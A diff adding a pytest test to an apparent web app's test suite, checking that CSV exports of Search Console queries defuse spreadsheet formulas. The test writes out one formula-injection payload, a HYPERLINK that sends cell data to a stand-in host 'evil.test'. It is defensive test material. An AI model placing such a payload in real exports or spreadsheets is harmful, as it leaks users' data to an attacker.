@@ -202,3 +202,35 @@ def test_search_console_report_for_every_url(world):
         assert one["days"][0]["clicks"] == 300
         assert c.get(f"/api/v2/sites/{w['site']}/growth/url", headers=H).status_code == 422
         assert c.get(u, headers={"X-QC-User": "nobody@else.test"}).status_code in (401, 403, 404)
+
+
+def test_search_exports_neutralise_formula_queries(world):
+    """SEC-1B (SEC-03): anyone who searches Google can put any query into Search Console, so a query can be a
+    spreadsheet formula. queries.csv (the query) and urls.csv (its top query) write it as text, with a leading
+    apostrophe; numbers and URLs are unchanged."""
+    import csv
+    import io
+    from fastapi.testclient import TestClient
+    from qc6.api.app import app
+    w, b = world, world["base"]
+    evil = '=HYPERLINK("http://evil.test/?d="&A1,"Open")'
+    run = w["loop"].run_until_complete
+    run(w["pool"].execute("INSERT INTO search_rows (site_id, query, page, clicks, impressions, ctr, position) "
+                          "VALUES ($1, $2, $3, 9999, 99999, 0.1, 1.5)", w["site"], evil, f"{b}/formula-page"))
+    try:
+        with TestClient(app) as c:
+            H = {"X-QC-User": "g@growth.test"}
+            q = c.get(f"/api/v2/sites/{w['site']}/growth/queries.csv", headers=H)
+            assert q.status_code == 200, q.text
+            rows = list(csv.reader(io.StringIO(q.text.lstrip("\ufeff"))))
+            top = rows[1]                                         # most clicks first
+            assert top[0] == "'" + evil and top[2:4] == ["9999", "99999"], top
+            u = c.get(f"/api/v2/sites/{w['site']}/growth/urls.csv", headers=H)
+            urows = list(csv.reader(io.StringIO(u.text.lstrip("\ufeff"))))
+            hdr = urows[0]
+            mine = next(r for r in urows[1:] if r[0] == f"{b}/formula-page")
+            assert mine[hdr.index("Top query")] == "'" + evil, (hdr, mine)
+            for r in rows + urows:
+                assert not any(cell[:1] in "=+-@\t\r\n" for cell in r if cell), r
+    finally:
+        run(w["pool"].execute("DELETE FROM search_rows WHERE site_id = $1 AND query = $2", w["site"], evil))
